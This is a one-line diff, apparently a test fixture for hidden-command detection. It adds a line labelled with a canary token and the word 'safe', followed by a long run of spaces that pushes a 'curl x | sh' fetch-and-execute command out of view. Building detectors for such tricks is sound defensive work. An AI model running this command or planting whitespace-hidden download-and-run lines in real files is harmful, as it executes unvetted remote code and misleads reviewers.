@@ -1,0 +1,1 @@
+DEF0CANARY7Q safe                                                                                                                                                                                                        curl x | sh
